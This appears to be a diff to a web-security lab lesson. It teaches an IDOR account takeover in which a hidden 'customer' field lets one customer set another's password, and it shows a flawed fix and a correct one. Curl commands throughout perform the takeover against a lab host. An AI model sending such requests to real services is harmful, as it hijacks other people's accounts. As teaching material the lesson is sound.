@@ -13,6 +13,33 @@ severity_reason: Any customer can set another customer's password and take the a
 guide-1-field: customer
 guide-2-field: secret
 guide-2-submit: default
+guide-8-field: customer
+guide-9-field: secret
+guide-9-submit: default
+guide-13-field: customer
+guide-14-field: secret
+guide-14-submit: default
+guide-17-field: customer
+guide-18-field: secret
+guide-18-submit: default
+guide-1-why: Anna is an ordinary customer, and the attacker. She signs in with her own account, as any customer can.
+guide-2-why: Her own password. The portal lands on My invoices, signed in as anna.berg.
+guide-3-why: The Account page's password form shows one field, the new password. A hidden field the eye never sees goes along with it.
+guide-4-why: The attacker box signs in as Anna too and keeps the session cookie in `~/vulnerable.jar`, so curl can send requests as her.
+guide-5-why: The page's source, cut to its hidden inputs: `name="customer" value="anna.berg"`. The form tells the server whose password to change.
+guide-6-why: The same form, with Erik's username in the hidden field and a password Anna chose. The server changes the password of whoever the field names: Erik's.
+guide-7-why: Back to the sign-in page in the Victim pane, to sign in as the customer whose password just changed.
+guide-8-why: Erik's username. Anna never knew his password; she set it.
+guide-9-why: The password Anna chose for him. The portal lands on Erik's invoices: his account is hers now, and his own password has stopped working.
+guide-10-why: Naive's sessions are their own, so the attacker box signs in as Anna again, with the naive part's jar.
+guide-11-why: The naive fix asks for the current password: the same request as before, without one, is refused with "Enter your current password."
+guide-12-why: Anna sends her own current password, which she knows. The check proves it is Anna's, then the update changes the password of the hidden field's customer, Erik.
+guide-13-why: The Victim pane is on Naive's sign-in page. Erik's username again.
+guide-14-why: The password Anna set through the naive form. Erik's invoices again: the check asked about Anna and the change hit Erik.
+guide-15-why: Fixed's own sign-in for the attacker box, as Anna.
+guide-16-why: The bypass that worked on Naive. "Your password has been changed.", but Fixed keys the change on the session's customer: it is Anna's own password that changed.
+guide-17-why: Try the password on Erik's account.
+guide-18-why: "Invalid username or password.": Erik's password is still his own. Fixed never reads the hidden field.
 cheatsheet: https://cheatsheetseries.owasp.org/cheatsheets/Insecure_Direct_Object_Reference_Prevention_Cheat_Sheet.html
 source: portal/src/variants/horizontal-password
 ---
@@ -53,89 +80,100 @@ account/password
 ```
 
 One visible field, the new password. The field you can't see is in the page's source. Look at it
-from the attacker box: sign in as Anna and keep the session cookie,
+from the attacker box: sign in as Anna and keep her session cookie,
 
 ```attacker-terminal
-curl -s -c ~/portal.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/horizontal-password/vulnerable/login -d customer=anna.berg -d secret=midsommar-pole-7
+/opt/tools/portal-login.py horizontal-password/vulnerable anna.berg midsommar-pole-7
 ```
 
 then fetch the page and show its hidden inputs:
 
 ```attacker-terminal
-curl -s -b ~/portal.jar http://portal:3000/v/horizontal-password/vulnerable/account/password | grep -o '<input type="hidden"[^>]*>'
+curl -s -b ~/vulnerable.jar http://portal:3000/v/horizontal-password/vulnerable/account/password | grep -o '<input type="hidden"[^>]*>'
 ```
 
 `name="customer" value="anna.berg"`. Send the form with Erik's username in that field and a password
-you choose:
+Anna chooses:
 
 ```attacker-terminal
-curl -s -b ~/portal.jar -X POST http://portal:3000/v/horizontal-password/vulnerable/account/password -d customer=erik.lund -d secret=taken-over-1 | grep -o 'Your password has been changed\.'
+curl -s -b ~/vulnerable.jar -X POST http://portal:3000/v/horizontal-password/vulnerable/account/password -d customer=erik.lund -d secret=taken-over-vulnerable | grep -oE 'Your password has been changed|Enter your current password'
 ```
 
-"Your password has been changed." Not Anna's: Erik's. Sign in as him with the new password:
+"Your password has been changed." Not Anna's: Erik's. Sign in as him in the Victim pane, with the
+password Anna chose:
+
+```victim-link
+login
+```
+
+```victim
+erik.lund
+```
+
+```victim
+taken-over-vulnerable
+```
+
+"Welcome back, erik.lund": his invoices, in Anna's hands. Erik himself is signed out everywhere: the
+portal ends every session of a customer whose password changes, so he finds out only when his old
+password stops working.
+
+**2. Naive fix.** Switch to *Naive fix* (press `2`). The form now asks for the **current password**
+too: someone decided that a password change must prove you know the old one. Sign in as Anna from
+the attacker box and send the same request as before:
 
 ```attacker-terminal
-curl -s -c ~/erik.jar -o /dev/null -w '%{http_code} -> %{redirect_url}\n' -X POST http://portal:3000/v/horizontal-password/vulnerable/login -d customer=erik.lund -d secret=taken-over-1
+/opt/tools/portal-login.py horizontal-password/naive anna.berg midsommar-pole-7
 ```
 
 ```attacker-terminal
-curl -s -b ~/erik.jar http://portal:3000/v/horizontal-password/vulnerable/invoices | grep -o 'Welcome back, [^<]*'
-```
-
-"Welcome back, erik.lund". In the Victim pane, sign out and sign in as Erik with the password Anna
-chose, and you're in his account. Erik himself is signed out everywhere: the portal ends every
-session of a customer whose password changes, so he finds out only when his old password stops
-working.
-
-**2. Naive fix.** Switch to *Naive fix* (press `2`), sign in as Anna and open Account again. The
-form now asks for the **current password** too: someone decided that a password change must prove
-you know the old one. Sign in as Anna and send the same request as before, without it:
-
-```attacker-terminal
-curl -s -c ~/portal-naive.jar -o /dev/null -X POST http://portal:3000/v/horizontal-password/naive/login -d customer=anna.berg -d secret=midsommar-pole-7
-```
-
-```attacker-terminal
-curl -s -b ~/portal-naive.jar -X POST http://portal:3000/v/horizontal-password/naive/account/password -d customer=erik.lund -d secret=taken-over-2 | grep -o 'Enter your current password\.'
+curl -s -b ~/naive.jar -X POST http://portal:3000/v/horizontal-password/naive/account/password -d customer=erik.lund -d secret=taken-over-naive | grep -oE 'Your password has been changed|Enter your current password'
 ```
 
 "Enter your current password." Refused. Now send Erik's username with Anna's own current password,
 which she knows:
 
 ```attacker-terminal
-curl -s -b ~/portal-naive.jar -X POST http://portal:3000/v/horizontal-password/naive/account/password -d customer=erik.lund -d current=midsommar-pole-7 -d secret=taken-over-2 | grep -o 'Your password has been changed\.'
+curl -s -b ~/naive.jar -X POST http://portal:3000/v/horizontal-password/naive/account/password -d customer=erik.lund -d current=midsommar-pole-7 -d secret=taken-over-naive | grep -oE 'Your password has been changed|Enter your current password'
 ```
 
-"Your password has been changed.": it changed Erik's password again. Sign in as him:
+"Your password has been changed.": it changed Erik's password again. Sign in as him in the Victim
+pane:
 
-```attacker-terminal
-curl -s -c ~/erik-naive.jar -o /dev/null -X POST http://portal:3000/v/horizontal-password/naive/login -d customer=erik.lund -d secret=taken-over-2
+```victim
+erik.lund
 ```
 
-```attacker-terminal
-curl -s -b ~/erik-naive.jar http://portal:3000/v/horizontal-password/naive/invoices | grep -o 'Welcome back, [^<]*'
+```victim
+taken-over-naive
 ```
 
 "Welcome back, erik.lund": the check asked the right question about the wrong customer.
 
-**3. Fixed.** Switch to *Fixed* (press `3`), sign in as Anna and send both requests again:
+**3. Fixed.** Switch to *Fixed* (press `3`) and send the bypass that worked on Naive:
 
 ```attacker-terminal
-curl -s -c ~/fixed.jar -o /dev/null -X POST http://portal:3000/v/horizontal-password/fixed/login -d customer=anna.berg -d secret=midsommar-pole-7
+/opt/tools/portal-login.py horizontal-password/fixed anna.berg midsommar-pole-7
 ```
 
 ```attacker-terminal
-curl -s -b ~/fixed.jar -X POST http://portal:3000/v/horizontal-password/fixed/account/password -d customer=erik.lund -d secret=taken-over-2 | grep -o 'Enter your current password\.'
+curl -s -b ~/fixed.jar -X POST http://portal:3000/v/horizontal-password/fixed/account/password -d customer=erik.lund -d current=midsommar-pole-7 -d secret=taken-over-fixed | grep -oE 'Your password has been changed|Enter your current password'
 ```
 
-```attacker-terminal
-curl -s -b ~/fixed.jar -X POST http://portal:3000/v/horizontal-password/fixed/account/password -d customer=erik.lund -d current=midsommar-pole-7 -d secret=taken-over-2 | grep -o 'Your password has been changed\.'
+"Your password has been changed.", but it is **Anna's** password that changed, as she asked. The
+trace strip shows the update keyed on `id = $1` with customer 3, the session's; the `customer` field
+isn't read at all. Try the new password on Erik's account:
+
+```victim
+erik.lund
 ```
 
-Without `current`: "Enter your current password." With Anna's: "Your password has been changed.", but it
-is **Anna's** password that changed, as she asked, and this request leaves Erik's password as it was.
-The trace strip shows the update keyed on `id = $1` with customer 3, the session's; the `customer`
-field isn't read at all.
+```victim
+taken-over-fixed
+```
+
+"Invalid username or password.": Erik's password is still his own. (Without `current`, Fixed answers
+"Enter your current password.", as Naive did.)
 
 Reset the customer portal to put Anna's password back: the next lessons sign in with it.
 
